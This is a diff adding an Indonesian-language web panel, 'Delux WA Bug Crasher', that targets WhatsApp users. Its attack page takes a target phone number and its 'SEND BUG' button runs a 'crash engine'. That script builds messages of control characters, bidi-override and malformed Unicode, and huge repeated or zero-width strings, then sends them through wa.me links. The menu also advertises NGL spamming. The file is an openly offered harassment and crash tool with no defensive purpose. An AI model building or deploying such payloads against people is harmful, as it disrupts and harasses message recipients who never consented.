@@ -1,0 +1,757 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Delux • WA Bug Crasher</title>
+    <style>
+        /* ===== RESET & BASE ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+        }
+        body {
+            background: #0a0a0a;
+            color: #e0e0e0;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 12px;
+        }
+        /* ===== APP CONTAINER ===== */
+        .app {
+            max-width: 480px;
+            width: 100%;
+            background: #121212;
+            border-radius: 28px;
+            box-shadow: 0 0 30px rgba(0, 255, 65, 0.15), 0 0 60px rgba(0, 255, 255, 0.05);
+            overflow: hidden;
+            border: 1px solid rgba(0, 255, 65, 0.2);
+            position: relative;
+        }
+        /* ===== SIDEBAR (toggle via hamburger) ===== */
+        .sidebar-toggle {
+            position: fixed;
+            top: 20px;
+            left: 20px;
+            z-index: 999;
+            background: rgba(0,0,0,0.8);
+            border: 1px solid #00ff41;
+            color: #00ff41;
+            padding: 10px 14px;
+            border-radius: 12px;
+            font-size: 22px;
+            cursor: pointer;
+            backdrop-filter: blur(6px);
+            display: none; /* will show on mobile via media query */
+        }
+        .sidebar {
+            position: fixed;
+            top: 0;
+            left: -280px;
+            width: 260px;
+            height: 100%;
+            background: #0d0d0d;
+            border-right: 2px solid #00ff41;
+            box-shadow: 4px 0 30px rgba(0,255,65,0.2);
+            padding: 30px 20px;
+            transition: left 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            z-index: 1000;
+            overflow-y: auto;
+        }
+        .sidebar.open {
+            left: 0;
+        }
+        .sidebar .brand {
+            font-size: 28px;
+            font-weight: 800;
+            color: #00ff41;
+            text-shadow: 0 0 20px rgba(0,255,65,0.5);
+            margin-bottom: 30px;
+            letter-spacing: 2px;
+        }
+        .sidebar .brand span {
+            color: #00ffff;
+            text-shadow: 0 0 20px rgba(0,255,255,0.4);
+        }
+        .sidebar .menu-item {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            padding: 14px 16px;
+            margin: 4px 0;
+            border-radius: 14px;
+            color: #aaa;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.2s;
+            border-left: 3px solid transparent;
+        }
+        .sidebar .menu-item:hover,
+        .sidebar .menu-item.active {
+            background: rgba(0, 255, 65, 0.08);
+            color: #00ff41;
+            border-left-color: #00ff41;
+            box-shadow: 0 0 20px rgba(0,255,65,0.05);
+        }
+        .sidebar .menu-item .icon {
+            font-size: 20px;
+            width: 28px;
+            text-align: center;
+        }
+        .sidebar .menu-item.logout {
+            margin-top: 30px;
+            color: #ff4466;
+            border-top: 1px solid #2a2a2a;
+            padding-top: 20px;
+        }
+        .sidebar .menu-item.logout:hover {
+            background: rgba(255,68,102,0.1);
+            border-left-color: #ff4466;
+            color: #ff4466;
+        }
+        /* overlay */
+        .sidebar-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.6);
+            backdrop-filter: blur(2px);
+            z-index: 999;
+            display: none;
+        }
+        .sidebar-overlay.show {
+            display: block;
+        }
+
+        /* ===== MAIN CONTENT ===== */
+        .main {
+            padding: 20px 18px 30px;
+        }
+        /* header */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 24px;
+        }
+        .header .title {
+            font-size: 26px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #00ff41, #00ffff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            letter-spacing: 1px;
+        }
+        .header .hamburger {
+            font-size: 28px;
+            color: #00ff41;
+            cursor: pointer;
+            display: none; /* shown on mobile */
+        }
+        /* page sections */
+        .page {
+            display: none;
+            animation: fadeSlide 0.3s ease;
+        }
+        .page.active {
+            display: block;
+        }
+        @keyframes fadeSlide {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* ===== DASHBOARD ===== */
+        .user-card {
+            background: #1a1a1a;
+            border-radius: 20px;
+            padding: 20px;
+            margin-bottom: 24px;
+            border: 1px solid #2a2a2a;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.4);
+        }
+        .user-card .label {
+            font-size: 13px;
+            color: #888;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        .user-card .value {
+            font-size: 20px;
+            font-weight: 600;
+            margin-top: 4px;
+            color: #00ff41;
+        }
+        .user-card .value small {
+            font-size: 14px;
+            font-weight: 400;
+            color: #aaa;
+            margin-left: 10px;
+        }
+        .quick-actions {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 12px;
+            margin: 20px 0 28px;
+        }
+        .quick-actions .qa-item {
+            background: #1a1a1a;
+            border-radius: 16px;
+            padding: 16px 8px;
+            text-align: center;
+            border: 1px solid #2a2a2a;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .quick-actions .qa-item:hover {
+            border-color: #00ff41;
+            box-shadow: 0 0 20px rgba(0,255,65,0.1);
+            transform: translateY(-2px);
+        }
+        .quick-actions .qa-item .icon {
+            font-size: 28px;
+            display: block;
+            margin-bottom: 6px;
+        }
+        .quick-actions .qa-item .name {
+            font-size: 12px;
+            color: #aaa;
+            font-weight: 500;
+        }
+        .recent {
+            background: #1a1a1a;
+            border-radius: 20px;
+            padding: 16px 18px;
+            border: 1px solid #2a2a2a;
+        }
+        .recent .title {
+            font-weight: 600;
+            margin-bottom: 12px;
+            color: #ccc;
+        }
+        .recent .item {
+            padding: 10px 0;
+            border-bottom: 1px solid #2a2a2a;
+            font-size: 14px;
+            color: #bbb;
+        }
+        .recent .item:last-child {
+            border-bottom: none;
+        }
+        .recent .item .time {
+            float: right;
+            color: #666;
+            font-size: 12px;
+        }
+
+        /* ===== EXECUTION PAGE ===== */
+        .attack-panel {
+            background: #1a1a1a;
+            border-radius: 24px;
+            padding: 24px 20px;
+            border: 1px solid #2a2a2a;
+            box-shadow: 0 0 40px rgba(0,255,65,0.03);
+        }
+        .attack-panel .title {
+            font-size: 18px;
+            font-weight: 600;
+            color: #00ff41;
+            margin-bottom: 20px;
+            letter-spacing: 0.5px;
+            text-shadow: 0 0 15px rgba(0,255,65,0.2);
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        .form-group label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            color: #aaa;
+            margin-bottom: 6px;
+            letter-spacing: 0.3px;
+        }
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 14px 16px;
+            background: #0d0d0d;
+            border: 1px solid #2a2a2a;
+            border-radius: 14px;
+            color: #fff;
+            font-size: 15px;
+            outline: none;
+            transition: border 0.2s, box-shadow 0.2s;
+        }
+        .form-group input:focus,
+        .form-group select:focus {
+            border-color: #00ff41;
+            box-shadow: 0 0 20px rgba(0,255,65,0.08);
+        }
+        .form-group input::placeholder {
+            color: #555;
+        }
+        .bug-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin: 16px 0 20px;
+        }
+        .bug-option {
+            background: #0d0d0d;
+            border: 1px solid #2a2a2a;
+            border-radius: 12px;
+            padding: 12px 8px;
+            text-align: center;
+            font-size: 13px;
+            font-weight: 500;
+            color: #aaa;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .bug-option:hover {
+            border-color: #00ffff;
+            color: #00ffff;
+            box-shadow: 0 0 20px rgba(0,255,255,0.05);
+        }
+        .bug-option.selected {
+            border-color: #00ff41;
+            color: #00ff41;
+            background: rgba(0,255,65,0.06);
+            box-shadow: 0 0 25px rgba(0,255,65,0.1);
+        }
+        .btn-send {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #00ff41, #00cc33);
+            border: none;
+            border-radius: 16px;
+            color: #0a0a0a;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            box-shadow: 0 0 30px rgba(0,255,65,0.2);
+        }
+        .btn-send:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 50px rgba(0,255,65,0.4);
+        }
+        .btn-send:active {
+            transform: scale(0.97);
+        }
+        .btn-send:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        /* ===== TOAST ===== */
+        .toast {
+            position: fixed;
+            bottom: 30px;
+            left: 50%;
+            transform: translateX(-50%) translateY(80px);
+            background: rgba(0,0,0,0.95);
+            backdrop-filter: blur(10px);
+            color: #fff;
+            padding: 14px 24px;
+            border-radius: 16px;
+            font-size: 14px;
+            border: 1px solid #00ff41;
+            box-shadow: 0 0 30px rgba(0,255,65,0.15);
+            opacity: 0;
+            transition: all 0.5s ease;
+            z-index: 9999;
+            max-width: 90%;
+            text-align: center;
+            pointer-events: none;
+        }
+        .toast.show {
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+        .toast.success { border-color: #00ff41; }
+        .toast.error { border-color: #ff4466; }
+        .toast.info { border-color: #00ffff; }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 600px) {
+            .app { border-radius: 0; max-width: 100%; }
+            .header .hamburger { display: block; }
+            .sidebar-toggle { display: block; }
+            .quick-actions { grid-template-columns: repeat(3, 1fr); gap: 8px; }
+            .bug-grid { grid-template-columns: 1fr 1fr; }
+        }
+        @media (max-width: 420px) {
+            .quick-actions { grid-template-columns: repeat(2, 1fr); }
+            .bug-grid { grid-template-columns: 1fr; }
+            .user-card .value { font-size: 17px; }
+        }
+        /* scrollbar */
+        ::-webkit-scrollbar { width: 4px; }
+        ::-webkit-scrollbar-track { background: #0a0a0a; }
+        ::-webkit-scrollbar-thumb { background: #00ff41; border-radius: 10px; }
+    </style>
+</head>
+<body>
+
+<!-- ===== SIDEBAR ===== -->
+<div class="sidebar-overlay" id="sidebarOverlay" onclick="closeSidebar()"></div>
+<div class="sidebar" id="sidebar">
+    <div class="brand">D<span>e</span>lux</div>
+    <div class="menu-item active" data-page="dashboard" onclick="navigate('dashboard')">
+        <span class="icon">📊</span> Dashboard
+    </div>
+    <div class="menu-item" data-page="profile" onclick="navigate('profile')">
+        <span class="icon">👤</span> Profile
+    </div>
+    <div class="menu-item" data-page="telegram" onclick="navigate('telegram')">
+        <span class="icon">✈️</span> Telegram
+    </div>
+    <div class="menu-item" data-page="whatsapp" onclick="navigate('whatsapp')">
+        <span class="icon">💬</span> WhatsApp
+    </div>
+    <div class="menu-item" data-page="chat" onclick="navigate('chat')">
+        <span class="icon">🤖</span> Chat AI
+    </div>
+    <div class="menu-item active" data-page="execution" onclick="navigate('execution')">
+        <span class="icon">⚡</span> Execution
+    </div>
+    <div class="menu-item" data-page="qr" onclick="navigate('qr')">
+        <span class="icon">📱</span> QR Generator
+    </div>
+    <div class="menu-item" data-page="tiktok" onclick="navigate('tiktok')">
+        <span class="icon">🎵</span> TikTok Download
+    </div>
+    <div class="menu-item" data-page="iphone" onclick="navigate('iphone')">
+        <span class="icon">📲</span> iPhone Quote
+    </div>
+    <div class="menu-item" data-page="spam" onclick="navigate('spam')">
+        <span class="icon">💣</span> Spam NGL
+    </div>
+    <div class="menu-item logout" onclick="logout()">
+        <span class="icon">🚪</span> Logout
+    </div>
+</div>
+
+<!-- ===== APP ===== -->
+<div class="app" id="app">
+    <!-- header -->
+    <div class="main">
+        <div class="header">
+            <span class="title">Delux</span>
+            <span class="hamburger" onclick="toggleSidebar()">☰</span>
+        </div>
+
+        <!-- ===== DASHBOARD PAGE ===== -->
+        <div class="page active" id="page-dashboard">
+            <div class="user-card">
+                <div class="label">User Information</div>
+                <div class="value">ndraa <small>Expired: 19/3/2021 11:56:35</small></div>
+            </div>
+            <div class="quick-actions">
+                <div class="qa-item" onclick="navigate('execution')">
+                    <span class="icon">⚡</span>
+                    <span class="name">Execution</span>
+                </div>
+                <div class="qa-item" onclick="navigate('chat')">
+                    <span class="icon">🤖</span>
+                    <span class="name">Chat AI</span>
+                </div>
+                <div class="qa-item" onclick="navigate('qr')">
+                    <span class="icon">📱</span>
+                    <span class="name">QR Generator</span>
+                </div>
+                <div class="qa-item" onclick="navigate('tiktok')">
+                    <span class="icon">🎵</span>
+                    <span class="name">Tiktok Download</span>
+                </div>
+                <div class="qa-item" onclick="navigate('iphone')">
+                    <span class="icon">📲</span>
+                    <span class="name">iPhone Quote</span>
+                </div>
+                <div class="qa-item" onclick="navigate('spam')">
+                    <span class="icon">💣</span>
+                    <span class="name">Spam NGL</span>
+                </div>
+            </div>
+            <div class="recent">
+                <div class="title">Recent Activity</div>
+                <div class="item">Login berhasil sebagai ndraa <span class="time">5m</span></div>
+                <div class="item">CapCut - Coba templat ini <span class="time">01-26</span></div>
+                <div class="item">CYT NDRAA · Base free juga kece wok <span class="time">01-26</span></div>
+            </div>
+        </div>
+
+        <!-- ===== EXECUTION PAGE ===== -->
+        <div class="page" id="page-execution">
+            <div class="attack-panel">
+                <div class="title">⚡ Attack Panel</div>
+                <div class="form-group">
+                    <label>Nomor Target</label>
+                    <input type="tel" id="targetNumber" placeholder="6285810665375" value="6285810665375">
+                </div>
+                <div class="form-group">
+                    <label>Select Bug</label>
+                    <select id="bugSelect">
+                        <option value="blank_ui">BLANK UI</option>
+                        <option value="delay_invis">DELAY INVIS</option>
+                        <option value="force_ui">FORCE UI</option>
+                        <option value="blank_ios">BLANK IOS</option>
+                        <option value="fish_jerk">Fish Jerk Bug</option>
+                        <option value="blank_01">BLANK 01</option>
+                        <option value="delay_moves">DELAY MOVES</option>
+                        <option value="force_up">FORCE UP</option>
+                        <option value="blank_02">BLANK 02</option>
+                    </select>
+                </div>
+                <div class="bug-grid" id="bugGrid">
+                    <div class="bug-option" data-bug="blank_ui" onclick="selectBug('blank_ui')">BLANK UI</div>
+                    <div class="bug-option" data-bug="delay_invis" onclick="selectBug('delay_invis')">DELAY INVIS</div>
+                    <div class="bug-option" data-bug="force_ui" onclick="selectBug('force_ui')">FORCE UI</div>
+                    <div class="bug-option" data-bug="blank_ios" onclick="selectBug('blank_ios')">BLANK IOS</div>
+                </div>
+                <button class="btn-send" id="sendBugBtn" onclick="sendBug()">SEND BUG</button>
+            </div>
+        </div>
+
+        <!-- ===== PLACEHOLDER PAGES (non-execution) ===== -->
+        <div class="page" id="page-profile"><div style="padding:40px 0;text-align:center;color:#666;">👤 Profile Page</div></div>
+        <div class="page" id="page-telegram"><div style="padding:40px 0;text-align:center;color:#666;">✈️ Telegram Page</div></div>
+        <div class="page" id="page-whatsapp"><div style="padding:40px 0;text-align:center;color:#666;">💬 WhatsApp Page</div></div>
+        <div class="page" id="page-chat"><div style="padding:40px 0;text-align:center;color:#666;">🤖 Chat AI Page</div></div>
+        <div class="page" id="page-qr"><div style="padding:40px 0;text-align:center;color:#666;">📱 QR Generator</div></div>
+        <div class="page" id="page-tiktok"><div style="padding:40px 0;text-align:center;color:#666;">🎵 TikTok Download</div></div>
+        <div class="page" id="page-iphone"><div style="padding:40px 0;text-align:center;color:#666;">📲 iPhone Quote</div></div>
+        <div class="page" id="page-spam"><div style="padding:40px 0;text-align:center;color:#666;">💣 Spam NGL</div></div>
+    </div>
+</div>
+
+<!-- ===== TOAST ===== -->
+<div class="toast" id="toast"></div>
+
+<script>
+    // ============================================================
+    // STATE
+    // ============================================================
+    let selectedBug = 'blank_ui';
+    let isSending = false;
+    let toastTimeout = null;
+
+    // ============================================================
+    // SIDEBAR
+    // ============================================================
+    function toggleSidebar() {
+        const sidebar = document.getElementById('sidebar');
+        const overlay = document.getElementById('sidebarOverlay');
+        sidebar.classList.toggle('open');
+        overlay.classList.toggle('show');
+    }
+    function closeSidebar() {
+        document.getElementById('sidebar').classList.remove('open');
+        document.getElementById('sidebarOverlay').classList.remove('show');
+    }
+
+    // ============================================================
+    // NAVIGATION
+    // ============================================================
+    function navigate(pageId) {
+        // hide all pages
+        document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+        // show target
+        const target = document.getElementById('page-' + pageId);
+        if (target) target.classList.add('active');
+        // update sidebar active
+        document.querySelectorAll('.sidebar .menu-item').forEach(item => item.classList.remove('active'));
+        const menuItem = document.querySelector(`.sidebar .menu-item[data-page="${pageId}"]`);
+        if (menuItem) menuItem.classList.add('active');
+        // close sidebar on mobile
+        closeSidebar();
+        // if execution page, we might want to focus
+    }
+
+    // ============================================================
+    // BUG SELECTION (grid + dropdown sync)
+    // ============================================================
+    function selectBug(bugId) {
+        selectedBug = bugId;
+        // update grid highlights
+        document.querySelectorAll('.bug-option').forEach(el => {
+            el.classList.toggle('selected', el.dataset.bug === bugId);
+        });
+        // sync dropdown
+        const select = document.getElementById('bugSelect');
+        if (select) select.value = bugId;
+        showToast('Bug dipilih: ' + bugId.toUpperCase(), 'info');
+    }
+
+    // sync dropdown change to grid
+    document.addEventListener('DOMContentLoaded', function() {
+        const select = document.getElementById('bugSelect');
+        if (select) {
+            select.addEventListener('change', function() {
+                selectBug(this.value);
+            });
+        }
+        // set default selected
+        selectBug('blank_ui');
+    });
+
+    // ============================================================
+    // TOAST
+    // ============================================================
+    function showToast(msg, type) {
+        const t = document.getElementById('toast');
+        if (toastTimeout) clearTimeout(toastTimeout);
+        t.textContent = msg;
+        t.className = 'toast';
+        if (type) t.classList.add(type);
+        t.classList.add('show');
+        toastTimeout = setTimeout(() => t.classList.remove('show'), 3500);
+    }
+
+    // ============================================================
+    // CRASH ENGINE (same as before)
+    // ============================================================
+    function generateControlChar() {
+        const c = ['\x00','\x01','\x02','\x03','\x04','\x05','\x06','\x07','\x08','\x0B','\x0C','\x0E','\x0F','\x10','\x11','\x12','\x13','\x14','\x15','\x16','\x17','\x18','\x19','\x1A','\x1B','\x1C','\x1D','\x1E','\x1F','\x7F'];
+        return c[Math.floor(Math.random() * c.length)];
+    }
+    function getRandomUnicode() {
+        const u = ['\u202E','\u202D','\u2066','\u2067','\u2068','\u2069','\u061C','\u200F','\u202C','\uFEFF','\uFFFE','\uD800\uDC00\uD800\uDC00\uD800\uDC00','\x00\x01\x02\x03\x04\x05'];
+        return u[Math.floor(Math.random() * u.length)];
+    }
+    function buildInfiniteLoop() {
+        let s = '';
+        for (let i=0; i<5000; i++) {
+            s += '🔁';
+            if (i%100===0) s += generateControlChar();
+        }
+        return s;
+    }
+    function buildUnicodePayload() {
+        let p = '';
+        for (let i=0; i<500; i++) {
+            p += getRandomUnicode() + 'x'.repeat(Math.floor(Math.random()*20)+1);
+        }
+        return p;
+    }
+    function buildCorruptMedia() {
+        return '📹 Corrupt Media: ' + 'A'.repeat(50000);
+    }
+    function sendWAMessage(number, text) {
+        const url = 'https://wa.me/' + number + '?text=' + encodeURIComponent(text);
+        window.open(url, '_blank');
+    }
+
+    function executeCrash(number) {
+        // Send 5 methods with delays
+        sendWAMessage(number, buildInfiniteLoop());
+        setTimeout(() => sendWAMessage(number, buildUnicodePayload()), 400);
+        setTimeout(() => sendWAMessage(number, buildCorruptMedia()), 800);
+        setTimeout(() => {
+            let zwc = '\u200B'.repeat(5000) + '\u200C'.repeat(5000) + '\u200D'.repeat(5000);
+            sendWAMessage(number, zwc);
+        }, 1200);
+        setTimeout(() => {
+            let cc = '';
+            for (let i=0; i<2000; i++) cc += generateControlChar();
+            sendWAMessage(number, cc);
+        }, 1600);
+    }
+
+    // ============================================================
+    // SEND BUG
+    // ============================================================
+    function sendBug() {
+        if (isSending) {
+            showToast('Masih mengirim bug, tunggu...', 'error');
+            return;
+        }
+        const input = document.getElementById('targetNumber');
+        let number = input.value.trim();
+        if (!number) {
+            showToast('Masukkan nomor target!', 'error');
+            return;
+        }
+        // clean number
+        number = number.replace(/[^0-9+]/g, '');
+        if (!number) {
+            showToast('Nomor tidak valid!', 'error');
+            return;
+        }
+        // get selected bug (just for display)
+        const bugLabel = document.getElementById('bugSelect').options[document.getElementById('bugSelect').selectedIndex].text;
+        isSending = true;
+        const btn = document.getElementById('sendBugBtn');
+        btn.disabled = true;
+        btn.textContent = 'MENGIRIM...';
+        showToast(`Menyerang ${number} dengan ${bugLabel}`, 'info');
+
+        // Execute crash
+        executeCrash(number);
+
+        // Re-enable after some time
+        setTimeout(() => {
+            isSending = false;
+            btn.disabled = false;
+            btn.textContent = 'SEND BUG';
+            showToast(`✅ Berhasil menyerang ${number}`, 'success');
+        }, 2500);
+    }
+
+    // ============================================================
+    // LOGOUT
+    // ============================================================
+    function logout() {
+        if (confirm('Yakin logout?')) {
+            showToast('Logout berhasil', 'info');
+            // reset to dashboard
+            navigate('dashboard');
+            closeSidebar();
+        }
+    }
+
+    // ============================================================
+    // KEYBOARD SHORTCUT: Enter on target input triggers send
+    // ============================================================
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter' && document.activeElement === document.getElementById('targetNumber')) {
+            sendBug();
+        }
+    });
+
+    // ============================================================
+    // INIT: load saved target from localStorage if any
+    // ============================================================
+    document.addEventListener('DOMContentLoaded', function() {
+        const savedTarget = localStorage.getItem('delux_target');
+        if (savedTarget) {
+            document.getElementById('targetNumber').value = savedTarget;
+        }
+        // save target on change
+        document.getElementById('targetNumber').addEventListener('change', function() {
+            localStorage.setItem('delux_target', this.value);
+        });
+        // set default page
+        navigate('dashboard');
+        console.log('%c╔═══════════════════════════════════════╗', 'color: #00ff41');
+        console.log('%c║          D E L U X   v2.0          ║', 'color: #00ff41');
+        console.log('%c║       BY WORM AIVA · OPETXDY      ║', 'color: #00ff41');
+        console.log('%c╚═══════════════════════════════════════╝', 'color: #00ff41');
+        console.log('%c🔮 Dark Neon Theme Active', 'color: #00ffff');
+        console.log('%c💀 Ready to crash WhatsApp targets', 'color: #ff4466');
+    });
+</script>
+
+</body>
+</html>
